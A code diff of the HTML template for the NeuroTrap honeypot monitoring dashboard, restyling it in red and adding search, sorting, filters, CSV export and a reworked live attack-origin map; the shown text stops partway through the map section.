@@ -3,16 +3,18 @@
 <head>
 <meta charset="UTF-8"/>
 <meta name="viewport" content="width=device-width,initial-scale=1.0"/>
+<meta name="theme-color" content="#0A0A0A"/>
 <title>NeuroTrap CADN — Security Operations Center</title>
-<link rel="stylesheet" href="/static/css/main.css?v=20"/>
+<link rel="icon" type="image/svg+xml" href="/static/img/favicon.svg"/>
+<link rel="manifest" href="/static/manifest.json"/>
+<link rel="stylesheet" href="/static/css/main.css?v=21"/>
 <link rel="preconnect" href="https://cdnjs.cloudflare.com"/>
 <link rel="preconnect" href="https://unpkg.com"/>
 <link rel="preconnect" href="https://cdn.jsdelivr.net"/>
 <link rel="preconnect" href="https://cdn.socket.io"/>
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" media="print" onload="this.media='all'"/>
 <noscript><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css"/></noscript>
-<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" media="print" onload="this.media='all'"/>
-<noscript><link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/></noscript>
+<link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/>
 </head>
 <body>
 <div class="bg-dots" aria-hidden="true"></div>
@@ -45,6 +47,7 @@
     <div class="nav-item" data-section="events" onclick="navigate('events',this)">
       <i class="fa-solid fa-bolt nav-icon"></i>
       Live Events
+      <span class="nav-dot" id="nav-dot-events" style="display:none"></span>
     </div>
     <div class="nav-item" data-section="environments" onclick="navigate('environments',this)">
       <i class="fa-solid fa-spider nav-icon"></i>
@@ -60,6 +63,7 @@
     <div class="nav-item" data-section="intel" onclick="navigate('intel',this)">
       <i class="fa-solid fa-globe nav-icon"></i>
       Threat Intel
+      <span class="nav-dot" id="nav-dot-intel" style="display:none"></span>
     </div>
     <div class="nav-item" data-section="geomap" onclick="navigate('geomap',this)">
       <i class="fa-solid fa-map-location-dot nav-icon"></i>
@@ -94,6 +98,7 @@
     <div class="system-status">
       <div class="status-online"></div>
       <span id="ws-sidebar-text">System Active</span>
+      <span id="ws-sidebar-uptime" style="color:var(--t4)"></span>
     </div>
   </div>
 </aside>
@@ -135,25 +140,25 @@
 
       <!-- KPIs -->
       <div class="kpi-grid">
-        <div class="kpi-card" style="--kc:#22d3ee">
+        <div class="kpi-card" style="--kc:#ff5252">
           <div class="kpi-icon"><i class="fa-solid fa-bolt"></i></div>
           <div><div class="kpi-val" id="kpi-events">0</div><div class="kpi-lbl">Total Events</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#10b981">
+        <div class="kpi-card" style="--kc:#4caf50">
           <div class="kpi-icon"><i class="fa-solid fa-satellite-dish"></i></div>
-          <div><div class="kpi-val" id="kpi-sessions" style="color:#10b981">0</div><div class="kpi-lbl">Active Sessions</div></div>
+          <div><div class="kpi-val" id="kpi-sessions" style="color:#4caf50">0</div><div class="kpi-lbl">Active Sessions</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#f43f5e">
-          <div class="kpi-icon"><i class="fa-solid fa-ban"></i></div>
-          <div><div class="kpi-val" id="kpi-blocked" style="color:#f43f5e">0</div><div class="kpi-lbl">IPs Blocked</div></div>
+        <div class="kpi-card" style="--kc:#e53935">
+          <div class="kpi-icon"><i class="fa-solid fa-eye"></i></div>
+          <div><div class="kpi-val" id="kpi-blocked" style="color:#e53935">0</div><div class="kpi-lbl">IPs Escalated</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#a855f7">
+        <div class="kpi-card" style="--kc:#b71c1c">
           <div class="kpi-icon"><i class="fa-solid fa-spider"></i></div>
-          <div><div class="kpi-val" id="kpi-envs" style="color:#a855f7">0</div><div class="kpi-lbl">Environments Deployed</div></div>
+          <div><div class="kpi-val" id="kpi-envs" style="color:#b71c1c">0</div><div class="kpi-lbl">Environments Deployed</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#f59e0b">
+        <div class="kpi-card" style="--kc:#ef5350">
           <div class="kpi-icon"><i class="fa-solid fa-triangle-exclamation"></i></div>
-          <div><div class="kpi-val" id="kpi-threat-level" style="color:#f59e0b">LOW</div><div class="kpi-lbl">Threat Level</div></div>
+          <div><div class="kpi-val" id="kpi-threat-level" style="color:#ef5350">LOW</div><div class="kpi-lbl">Threat Level</div></div>
         </div>
       </div>
 
@@ -161,9 +166,9 @@
       <div class="grid-2-1 mb-4">
         <div class="card" style="display:flex;flex-direction:column">
           <div class="card-head">
-            <i class="fa-solid fa-terminal" style="color:#22d3ee"></i>
+            <i class="fa-solid fa-terminal" style="color:#ff5252"></i>
             Live Feed
-            <span id="feed-rate" style="font-family:var(--mono);font-size:10px;color:#475569;margin-left:6px">—/min</span>
+            <span id="feed-rate" style="font-family:var(--mono);font-size:10px;color:#707070;margin-left:6px">—/min</span>
             <div class="live-badge"><div class="live-dot"></div>LIVE</div>
           </div>
           <div class="feed-filters">
@@ -192,7 +197,7 @@
 
         <div class="card" style="display:flex;flex-direction:column">
           <div class="card-head">
-            <i class="fa-solid fa-earth-americas" style="color:#22d3ee"></i>
+            <i class="fa-solid fa-earth-americas" style="color:#ff5252"></i>
             Top Attack Origins
             <a href="javascript:navigate('intel',document.querySelector('[data-section=intel]'))" style="margin-left:auto;font-size:10px;color:var(--accent);font-weight:600;letter-spacing:.5px;text-transform:uppercase">View Map →</a>
           </div>
@@ -205,11 +210,11 @@
       <!-- Row 2: Timeline + Breakdown + Envs -->
       <div class="grid-3 mb-4">
         <div class="card col-span-2">
-          <div class="card-head"><i class="fa-solid fa-chart-line" style="color:#6366f1"></i>Attack Timeline <span style="font-weight:400;color:var(--t3);text-transform:none;letter-spacing:0;font-size:11px;margin-left:4px">last 60 min</span></div>
+          <div class="card-head"><i class="fa-solid fa-chart-line" style="color:#e53935"></i>Attack Timeline <span style="font-weight:400;color:var(--t3);text-transform:none;letter-spacing:0;font-size:11px;margin-left:4px">last 60 min</span></div>
           <div class="card-body"><canvas id="timeline-chart" style="max-height:180px"></canvas></div>
         </div>
         <div class="card">
-          <div class="card-head"><i class="fa-solid fa-chart-pie" style="color:#a855f7"></i>Distribution</div>
+          <div class="card-head"><i class="fa-solid fa-chart-pie" style="color:#b71c1c"></i>Distribution</div>
           <div class="card-body">
             <div class="breakdown-wrap" style="min-height:180px">
               <canvas id="breakdown-chart"></canvas>
@@ -225,7 +230,7 @@
       <!-- Row 3: Threat table -->
       <div class="card mb-4">
         <div class="card-head">
-          <i class="fa-solid fa-skull-crossbones" style="color:#f43f5e"></i>
+          <i class="fa-solid fa-skull-crossbones" style="color:#e53935"></i>
           Top Threat Actors
           <span id="attacker-count" style="color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px;margin-left:4px"></span>
         </div>
@@ -251,7 +256,7 @@
 
       <!-- Row 4: Active envs -->
       <div class="card">
-        <div class="card-head"><i class="fa-solid fa-spider" style="color:#a855f7"></i>Active Deception Environments</div>
+        <div class="card-head"><i class="fa-solid fa-spider" style="color:#b71c1c"></i>Active Deception Environments</div>
         <div class="card-body">
           <div id="env-cards" style="display:grid;grid-template-columns:repeat(auto-fill,minmax(280px,1fr));gap:10px">
             <div style="color:var(--t4);font-size:12px;padding:12px;grid-column:1/-1"><i class="fa-solid fa-server" style="margin-right:6px"></i>No active environments</div>
@@ -269,18 +274,21 @@
         <div class="page-subtitle">All tracked attacker profiles with behavioral analysis</div>
       </div>
       <div class="card">
-        <div class="card-head"><i class="fa-solid fa-skull-crossbones" style="color:#f43f5e"></i>Attacker Profiles <span id="full-attacker-count" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
+        <div class="card-head"><i class="fa-solid fa-skull-crossbones" style="color:#e53935"></i>Attacker Profiles <span id="full-attacker-count" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
+        <div style="padding:10px 16px 4px">
+          <input type="text" id="attackers-search" class="filter-input" placeholder="Search by IP, intent, or tier…" oninput="filterFullAttackers()" style="width:100%;max-width:340px">
+        </div>
         <div style="overflow-x:auto">
           <table class="data-table">
             <thead><tr>
-              <th><i class="fa-solid fa-network-wired"></i> IP Address</th>
-              <th><i class="fa-solid fa-gauge-high"></i> Score</th>
-              <th><i class="fa-solid fa-crosshairs"></i> Intent</th>
-              <th><i class="fa-solid fa-user-secret"></i> Tier</th>
-              <th><i class="fa-solid fa-diagram-project"></i> TTPs</th>
-              <th><i class="fa-solid fa-terminal"></i> Commands</th>
-              <th><i class="fa-solid fa-calendar"></i> First Seen</th>
-              <th><i class="fa-solid fa-clock"></i> Last Seen</th>
+              <th class="sortable-th" onclick="sortFullAttackers('src_ip')"><i class="fa-solid fa-network-wired"></i> IP Address <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('threat_score')"><i class="fa-solid fa-gauge-high"></i> Score <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('classified_intent')"><i class="fa-solid fa-crosshairs"></i> Intent <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('attacker_tier')"><i class="fa-solid fa-user-secret"></i> Tier <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('ttps')"><i class="fa-solid fa-diagram-project"></i> TTPs <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('total_commands')"><i class="fa-solid fa-terminal"></i> Commands <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('first_seen')"><i class="fa-solid fa-calendar"></i> First Seen <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
+              <th class="sortable-th" onclick="sortFullAttackers('last_seen')"><i class="fa-solid fa-clock"></i> Last Seen <i class="fa-solid fa-sort" style="opacity:.4;font-size:9px"></i></th>
               <th></th>
             </tr></thead>
             <tbody id="full-attackers-tbody">
@@ -288,6 +296,7 @@
             </tbody>
           </table>
         </div>
+        <div id="attackers-pagination" class="pagination-bar"></div>
       </div>
     </section>
 
@@ -301,8 +310,10 @@
       </div>
       <div class="card" style="display:flex;flex-direction:column;min-height:600px">
         <div class="card-head">
-          <i class="fa-solid fa-bolt" style="color:#22d3ee"></i>Event Stream
+          <i class="fa-solid fa-bolt" style="color:#ff5252"></i>Event Stream
           <div class="live-badge" style="margin-left:0"><div class="live-dot"></div>LIVE</div>
+          <button id="events-autoscroll-btn" class="btn btn-sm btn-secondary active" onclick="toggleEventsAutoScroll()" title="Auto-scroll"><i class="fa-solid fa-arrow-down-long"></i> Auto-scroll</button>
+          <span style="font-family:var(--mono);font-size:11px;color:var(--t3)" id="events-eps">0.0 events/s</span>
           <div style="margin-left:auto;display:flex;gap:6px">
             <select id="events-filter-type" class="btn btn-sm btn-secondary" style="font-size:11px" onchange="applyEventsFilter()">
               <option value="">All types</option>
@@ -338,7 +349,7 @@
 
       <!-- Live Sensors -->
       <div class="card" style="margin-bottom:16px">
-        <div class="card-head"><i class="fa-solid fa-network-wired" style="color:#22d3ee"></i>Live Sensors <span id="sensors-summary" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
+        <div class="card-head"><i class="fa-solid fa-network-wired" style="color:#ff5252"></i>Live Sensors <span id="sensors-summary" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
         <div class="card-body">
           <div id="sensors-grid" style="display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:12px">
             <div style="color:var(--t4);font-size:12px">Loading sensors…</div>
@@ -348,7 +359,7 @@
 
       <!-- Recent Sessions -->
       <div class="card" style="margin-bottom:16px">
-        <div class="card-head"><i class="fa-solid fa-terminal" style="color:#f59e0b"></i>Recent Attacker Sessions <span id="sessions-count" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
+        <div class="card-head"><i class="fa-solid fa-terminal" style="color:#ef5350"></i>Recent Attacker Sessions <span id="sessions-count" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
         <div style="overflow-x:auto">
           <table class="data-table">
             <thead><tr><th>Source IP</th><th>Protocol</th><th>Username</th><th>Commands</th><th>Duration</th><th>Time</th><th></th></tr></thead>
@@ -361,7 +372,7 @@
 
       <!-- Deception Environments -->
       <div class="card">
-        <div class="card-head"><i class="fa-solid fa-spider" style="color:#a855f7"></i>Dynamic Deception Environments <span id="envs-count" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
+        <div class="card-head"><i class="fa-solid fa-spider" style="color:#b71c1c"></i>Dynamic Deception Environments <span id="envs-count" style="margin-left:auto;color:var(--t3);font-weight:400;text-transform:none;letter-spacing:0;font-size:11px"></span></div>
         <div class="card-body">
           <div id="envs-full" style="display:grid;grid-template-columns:repeat(auto-fill,minmax(300px,1fr));gap:12px">
             <div style="color:var(--t4);font-size:12px"><i class="fa-solid fa-server" style="margin-right:6px"></i>No active environments</div>
@@ -376,17 +387,30 @@
     <section class="section" id="sec-responses">
       <div class="page-header">
         <div class="page-title">Response Log</div>
-        <div class="page-subtitle">Autonomous response actions taken by the Response Engine</div>
+        <div class="page-subtitle">Autonomous deception actions taken by the Response Engine — attract, engage, and collect</div>
       </div>
       <div class="card">
-        <div class="card-head"><i class="fa-solid fa-shield-halved" style="color:#6366f1"></i>Response Actions</div>
+        <div class="card-head"><i class="fa-solid fa-eye" style="color:#e53935"></i>Engagement Actions</div>
+        <div style="display:flex;flex-wrap:wrap;gap:8px;padding:12px 16px 4px">
+          <select id="resp-filter-action" class="filter-input" onchange="filterResponses()">
+            <option value="">All actions</option>
+            <option value="escalate_monitoring">Escalate monitoring</option>
+            <option value="deep_capture">Deep capture</option>
+            <option value="adaptive_delay">Adaptive delay</option>
+            <option value="log_only">Log only</option>
+          </select>
+          <input type="text" id="resp-filter-ip" class="filter-input" placeholder="Source IP…" oninput="filterResponses()" style="width:150px">
+          <input type="number" id="resp-filter-score-min" class="filter-input" placeholder="Min score" oninput="filterResponses()" style="width:100px">
+          <input type="number" id="resp-filter-score-max" class="filter-input" placeholder="Max score" oninput="filterResponses()" style="width:100px">
+          <input type="date" id="resp-filter-date" class="filter-input" oninput="filterResponses()" style="width:150px">
+        </div>
         <div style="overflow-x:auto">
           <table class="data-table">
             <thead><tr>
-              <th>Action</th><th>Source IP</th><th>Score</th><th>Timestamp</th>
+              <th></th><th>Action</th><th>Source IP</th><th>Score</th><th>Timestamp</th>
             </tr></thead>
             <tbody id="response-tbody">
-              <tr><td colspan="4" style="text-align:center;color:var(--t4);padding:28px;font-family:var(--sans)">No response actions logged</td></tr>
+              <tr><td colspan="5" style="text-align:center;color:var(--t4);padding:28px;font-family:var(--sans)">No response actions logged</td></tr>
             </tbody>
           </table>
         </div>
@@ -404,18 +428,22 @@
 
       <!-- KPIs -->
       <div class="inno-kpi-row" style="grid-template-columns:repeat(3,1fr)">
-        <div class="kpi-card" style="--kc:#22d3ee"><div class="kpi-icon"><i class="fa-solid fa-crosshairs"></i></div><div><div class="kpi-val" id="intel-kpi-iocs">—</div><div class="kpi-lbl">Total IOCs</div></div></div>
-        <div class="kpi-card" style="--kc:#f59e0b"><div class="kpi-icon"><i class="fa-solid fa-earth-americas"></i></div><div><div class="kpi-val" id="intel-kpi-countries" style="color:#f59e0b">—</div><div class="kpi-lbl">Countries Seen</div></div></div>
-        <div class="kpi-card" style="--kc:#f43f5e"><div class="kpi-icon"><i class="fa-solid fa-skull-crossbones"></i></div><div><div class="kpi-val" id="intel-kpi-top" style="color:#f43f5e">—</div><div class="kpi-lbl">Top Threat IP</div></div></div>
+        <div class="kpi-card" style="--kc:#ff5252"><div class="kpi-icon"><i class="fa-solid fa-crosshairs"></i></div><div><div class="kpi-val" id="intel-kpi-iocs">—</div><div class="kpi-lbl">Total IOCs</div></div></div>
+        <div class="kpi-card" style="--kc:#ef5350"><div class="kpi-icon"><i class="fa-solid fa-earth-americas"></i></div><div><div class="kpi-val" id="intel-kpi-countries" style="color:#ef5350">—</div><div class="kpi-lbl">Countries Seen</div></div></div>
+        <div class="kpi-card" style="--kc:#e53935"><div class="kpi-icon"><i class="fa-solid fa-skull-crossbones"></i></div><div><div class="kpi-val" id="intel-kpi-top" style="color:#e53935">—</div><div class="kpi-lbl">Top Threat IP</div></div></div>
       </div>
 
       <!-- IOC Feed + Country Breakdown + Top Ports -->
       <div class="grid-2-1 mb-4">
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-list-ul" style="color:#22d3ee"></i>
+            <i class="fa-solid fa-list-ul" style="color:#ff5252"></i>
             IOC Feed — Top Threat IPs
-            <button class="btn btn-sm btn-secondary" style="margin-left:auto" onclick="loadIntel()"><i class="fa-solid fa-rotate"></i></button>
+            <button class="btn btn-sm btn-secondary" style="margin-left:auto" onclick="exportIocCsv()" title="Export CSV"><i class="fa-solid fa-file-csv"></i></button>
+            <button class="btn btn-sm btn-secondary" id="intel-refresh-btn" onclick="loadIntel()"><i class="fa-solid fa-rotate"></i></button>
+          </div>
+          <div style="padding:10px 16px 4px">
+            <input type="text" id="intel-ioc-search" class="filter-input" placeholder="Search IOCs by IP, intent, or country…" oninput="filterIocTable()" style="width:100%;max-width:340px">
           </div>
           <div style="overflow-x:auto">
             <table class="data-table">
@@ -427,7 +455,7 @@
                   <th>Country</th>
                   <th>Sessions</th>
                   <th>TTPs</th>
-                  <th>Status</th>
+                  <th>Monitoring</th>
                 </tr>
               </thead>
               <tbody id="intel-ioc-tbody">
@@ -439,13 +467,13 @@
 
         <div style="display:flex;flex-direction:column;gap:16px">
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-flag" style="color:#f59e0b"></i>Top Source Countries</div>
+            <div class="card-head"><i class="fa-solid fa-flag" style="color:#ef5350"></i>Top Source Countries</div>
             <div class="card-body scroll-list" id="intel-countries" style="min-height:180px">
               <div class="feed-empty"><i class="fa-solid fa-globe"></i>Loading…</div>
             </div>
           </div>
           <div class="card">
-            <div class="card-head"><i class="fa-solid fa-plug" style="color:#a855f7"></i>Top Targeted Ports</div>
+            <div class="card-head"><i class="fa-solid fa-plug" style="color:#b71c1c"></i>Top Targeted Ports</div>
             <div class="card-body scroll-short" id="intel-ports" style="min-height:120px">
               <div class="feed-empty"><i class="fa-solid fa-ethernet"></i>Loading…</div>
             </div>
@@ -455,7 +483,7 @@
 
       <!-- Attack type dist + Campaigns -->
       <div class="card mb-4">
-        <div class="card-head"><i class="fa-solid fa-chart-bar" style="color:#6366f1"></i>Attack Type Distribution</div>
+        <div class="card-head"><i class="fa-solid fa-chart-bar" style="color:#e53935"></i>Attack Type Distribution</div>
         <div class="card-body" id="intel-attack-dist" style="min-height:120px">
           <div class="feed-empty"><i class="fa-solid fa-chart-simple"></i>Loading…</div>
         </div>
@@ -474,28 +502,28 @@
 
       <!-- KPIs -->
       <div class="inno-kpi-row" style="grid-template-columns:repeat(4,minmax(0,1fr))">
-        <div class="kpi-card" style="--kc:#f43f5e">
+        <div class="kpi-card" style="--kc:#e53935">
           <div class="kpi-icon"><i class="fa-solid fa-crosshairs"></i></div>
           <div><div class="kpi-val" id="mitre-kpi-techs">—</div><div class="kpi-lbl">Techniques</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#f59e0b">
+        <div class="kpi-card" style="--kc:#ef5350">
           <div class="kpi-icon"><i class="fa-solid fa-layer-group"></i></div>
-          <div><div class="kpi-val" id="mitre-kpi-tactics" style="color:#f59e0b">—</div><div class="kpi-lbl">Tactics Covered</div></div>
+          <div><div class="kpi-val" id="mitre-kpi-tactics" style="color:#ef5350">—</div><div class="kpi-lbl">Tactics Covered</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#6366f1">
+        <div class="kpi-card" style="--kc:#e53935">
           <div class="kpi-icon"><i class="fa-solid fa-bolt"></i></div>
-          <div><div class="kpi-val" id="mitre-kpi-hits" style="color:#6366f1">—</div><div class="kpi-lbl">Total TTP Hits</div></div>
+          <div><div class="kpi-val" id="mitre-kpi-hits" style="color:#e53935">—</div><div class="kpi-lbl">Total TTP Hits</div></div>
         </div>
-        <div class="kpi-card" style="--kc:#10b981">
+        <div class="kpi-card" style="--kc:#4caf50">
           <div class="kpi-icon"><i class="fa-solid fa-trophy"></i></div>
-          <div><div class="kpi-val" id="mitre-kpi-top" style="color:#10b981;font-size:12px">—</div><div class="kpi-lbl">Top Tactic</div></div>
+          <div><div class="kpi-val" id="mitre-kpi-top" style="color:#4caf50;font-size:12px">—</div><div class="kpi-lbl">Top Tactic</div></div>
         </div>
       </div>
 
       <!-- Navigator heatmap -->
       <div class="card mb-4">
         <div class="card-head">
-          <i class="fa-solid fa-table-cells" style="color:#f43f5e"></i>
+          <i class="fa-solid fa-table-cells" style="color:#e53935"></i>
           ATT&amp;CK Navigator
           <span id="mitre-last-updated" style="margin-left:8px;font-size:11px;color:var(--text-muted);font-weight:400"></span>
           <div class="live-badge" style="margin-left:auto"><div class="live-dot"></div>LIVE</div>
@@ -509,13 +537,13 @@
         <div style="padding:4px 20px 10px;font-size:10px;color:var(--text-muted);display:flex;align-items:center;gap:16px">
           <span>Intensity:</span>
           <span style="display:flex;align-items:center;gap:4px">
-            <span style="width:12px;height:12px;background:#f43f5e22;border:1px solid #f43f5e44;border-radius:2px;display:inline-block"></span>Low
+            <span style="width:12px;height:12px;background:#e5393522;border:1px solid #e5393544;border-radius:2px;display:inline-block"></span>Low
           </span>
           <span style="display:flex;align-items:center;gap:4px">
-            <span style="width:12px;height:12px;background:#f43f5e77;border:1px solid #f43f5e88;border-radius:2px;display:inline-block"></span>Medium
+            <span style="width:12px;height:12px;background:#e5393577;border:1px solid #e5393588;border-radius:2px;display:inline-block"></span>Medium
           </span>
           <span style="display:flex;align-items:center;gap:4px">
-            <span style="width:12px;height:12px;background:#f43f5ecc;border:1px solid #f43f5eee;border-radius:2px;display:inline-block"></span>High
+            <span style="width:12px;height:12px;background:#e53935cc;border:1px solid #e53935ee;border-radius:2px;display:inline-block"></span>High
           </span>
           <span style="margin-left:auto;font-size:10px;color:var(--text-muted)">Click any technique for details</span>
         </div>
@@ -527,7 +555,7 @@
         <!-- Top Techniques table -->
         <div class="card" style="display:flex;flex-direction:column">
           <div class="card-head">
-            <i class="fa-solid fa-ranking-star" style="color:#f59e0b"></i>
+            <i class="fa-solid fa-ranking-star" style="color:#ef5350"></i>
             Top Observed Techniques
           </div>
           <div style="overflow-x:auto">
@@ -549,7 +577,7 @@
         <!-- Technique Detail Panel -->
         <div class="card">
           <div class="card-head">
-            <i class="fa-solid fa-file-shield" style="color:#6366f1"></i>
+            <i class="fa-solid fa-file-shield" style="color:#e53935"></i>
             Technique Detail
           </div>
           <div id="mitre-detail-panel" style="padding:16px;max-height:400px;overflow-y:auto">
@@ -564,96 +592,77 @@
     </section>
 
     <!-- ═══════════════════════════
-         GEO MAP
+         GLOBAL THREAT INTELLIGENCE MAP
     ═══════════════════════════ -->
     <section class="section" id="sec-geomap">
       <div class="page-header">
-        <div class="page-title">Geo Map</div>
-        <div class="page-subtitle">Real-time global attack origin tracker · Oberasbach, Bavaria DE server · Auto-refreshes every 30s</div>
+        <div class="page-title tmap-title">Global Threat Intelligence</div>
+        <div class="page-subtitle">Real attacks against this honeypot deployment — no simulated or third-party data</div>
       </div>
 
-      <!-- KPIs -->
-      <div class="inno-kpi-row" style="grid-template-columns:repeat(4,1fr)">
-        <div class="kpi-card" style="--kc:#22d3ee">
-          <div class="kpi-icon"><i class="fa-solid fa-crosshairs"></i></div>
-          <div><div class="kpi-val" id="geo-kpi-total">—</div><div class="kpi-lbl">Total Attackers</div></div>
-        </div>
-        <div class="kpi-card" style="--kc:#f59e0b">
-          <div class="kpi-icon"><i class="fa-solid fa-earth-americas"></i></div>
-          <div><div class="kpi-val" id="geo-kpi-countries" style="color:#f59e0b">—</div><div class="kpi-lbl">Countries</div></div>
-        </div>
-        <div class="kpi-card" style="--kc:#f43f5e">
-          <div class="kpi-icon"><i class="fa-solid fa-bolt"></i></div>
-          <div><div class="kpi-val" id="geo-kpi-active" style="color:#f43f5e">—</div><div class="kpi-lbl">High Threat</div></div>
-        </div>
-        <div class="kpi-card" style="--kc:#10b981">
-          <div class="kpi-icon"><i class="fa-solid fa-location-dot"></i></div>
-          <div><div class="kpi-val" id="geo-kpi-mapped" style="color:#10b981">—</div><div class="kpi-lbl">Geo-Located</div></div>
-        </div>
-      </div>
-
-      <!-- Full-width live map -->
-      <div class="card mb-4" style="overflow:hidden" id="geo-map-card">
+      <!-- Full-page live map -->
+      <div class="card" style="overflow:hidden" id="tmap-card">
         <div class="card-head">
-          <i class="fa-solid fa-satellite-dish" style="color:#22d3ee"></i>
+          <i class="fa-solid fa-satellite-dish" style="color:#ff5252"></i>
           Global Attack Tracker
-          <div class="live-badge"><div class="live-dot"></div>LIVE</div>
-          <span id="geo-last-updated" style="margin-left:4px;font-size:11px;color:var(--text-muted);font-weight:400"></span>
           <div style="margin-left:auto;display:flex;gap:6px;align-items:center">
-            <span id="geo-apm-badge" style="font-size:10px;font-family:var(--font-mono);color:#f59e0b;background:rgba(245,158,11,0.1);border:1px solid rgba(245,158,11,0.25);border-radius:4px;padding:2px 8px;display:none">
-              <i class="fa-solid fa-arrow-trend-up" style="font-size:8px;margin-right:3px"></i><span id="geo-apm-val">0</span>/min
-            </span>
-            <button class="btn btn-sm btn-secondary" onclick="reloadGeoMap()">
-              <i class="fa-solid fa-rotate"></i> Refresh
+            <select id="tmap-window-select" class="filter-input" style="font-size:11px" onchange="ThreatMap.setWindow(parseInt(this.value))">
+              <option value="120" selected>Live (last 2 min)</option>
+              <option value="300">Last 5 min</option>
+              <option value="1800">Last 30 min</option>
+              <option value="3600">Last 1 hour</option>
+              <option value="86400">Last 24 hours</option>
+            </select>
+            <button class="btn btn-sm btn-secondary" id="tmap-play-btn" onclick="ThreatMap.togglePlay()" title="Play/Pause">
+              <i class="fa-solid fa-pause"></i>
+            </button>
+            <button class="btn btn-sm btn-secondary" onclick="ThreatMap.resetZoom()" title="Reset zoom">
+              <i class="fa-solid fa-magnifying-glass-minus"></i>
             </button>
             <button class="btn btn-sm btn-secondary" onclick="toggleGeoFullscreen()" id="geo-fullscreen-btn" title="Fullscreen map">
               <i class="fa-solid fa-expand"></i>
             </button>
           </div>
         </div>
-        <div style="position:relative" id="geo-map-wrap">
-          <div class="geo-scan-line"></div>
-          <div id="geomap-map" style="height:clamp(480px,calc(100vh - 300px),820px);width:100%"></div>
-          <!-- Legend overlay -->
-          <div class="geo-legend-overlay">
-            <div style="font-size:9px;font-weight:700;color:var(--text-muted);text-transform:uppercase;letter-spacing:.1em;margin-bottom:6px">Threat Level</div>
-            <div class="geo-legend-row"><div class="geo-legend-dot" style="background:#f43f5e;box-shadow:0 0 8px #f43f5e99"></div>Critical (90+)</div>
-            <div class="geo-legend-row"><div class="geo-legend-dot" style="background:#f59e0b;box-shadow:0 0 8px #f59e0b99"></div>High (70–89)</div>
-            <div class="geo-legend-row"><div class="geo-legend-dot" style="background:#a855f7;box-shadow:0 0 8px #a855f799"></div>Medium (40–69)</div>
-            <div class="geo-legend-row"><div class="geo-legend-dot" style="background:#22d3ee;box-shadow:0 0 8px #22d3ee99"></div>Low (&lt;40)</div>
-            <div style="border-top:1px solid rgba(255,255,255,0.07);margin-top:6px;padding-top:7px">
-              <div class="geo-legend-row"><div class="geo-legend-dot" style="background:#10b981;box-shadow:0 0 10px #10b98199"></div>NeuroTrap Server</div>
-            </div>
-          </div>
-          <!-- Bottom stats strip -->
-          <div class="geo-stats-strip">
-            <i class="fa-solid fa-circle" style="color:#10b981;font-size:7px;margin-right:5px"></i>
-            <span style="color:var(--text-primary,#f8fafc);font-weight:600">Oberasbach, DE</span>
-            <span style="margin:0 10px;opacity:0.2">|</span>
-            <i class="fa-solid fa-crosshairs" style="color:#22d3ee;margin-right:4px;font-size:9px"></i>
-            <span id="geo-stat-total">—</span>&nbsp;attackers
-            <span style="margin:0 10px;opacity:0.2">|</span>
-            <i class="fa-solid fa-earth-americas" style="color:#f59e0b;margin-right:4px;font-size:9px"></i>
-            <span id="geo-stat-countries">—</span>&nbsp;countries
-            <span style="margin:0 10px;opacity:0.2">|</span>
-            <i class="fa-regular fa-clock" style="color:#a855f7;margin-right:4px;font-size:9px"></i>
-            <span id="geo-stat-time" style="color:var(--text-primary,#f8fafc)">—</span>
-          </div>
-        </div>
-      </div>
 
-      <!-- Attacker IP grid -->
-      <div class="card">
-        <div class="card-head">
-          <i class="fa-solid fa-crosshairs" style="color:#22d3ee"></i>
-          Attackers
-          <span id="geomap-ip-count" style="margin-left:6px;font-size:11px;color:var(--text-muted);font-weight:400"></span>
-          <button class="btn btn-sm btn-secondary" style="margin-left:auto" onclick="reloadGeoMap()">
-            <i class="fa-solid fa-rotate"></i> Refresh
-          </button>
+        <div id="tmap-down-banner" style="display:none;align-items:center;gap:8px;padding:8px 16px;background:rgba(255,23,68,0.08);border-bottom:1px solid rgba(255,23,68,0.25);color:#FF1744;font-size:12px;font-family:var(--mono)">
+          <i class="fa-solid fa-triangle-exclamation"></i> No live feed available — showing last known data.
         </div>
-        <div id="geomap-ip-list">
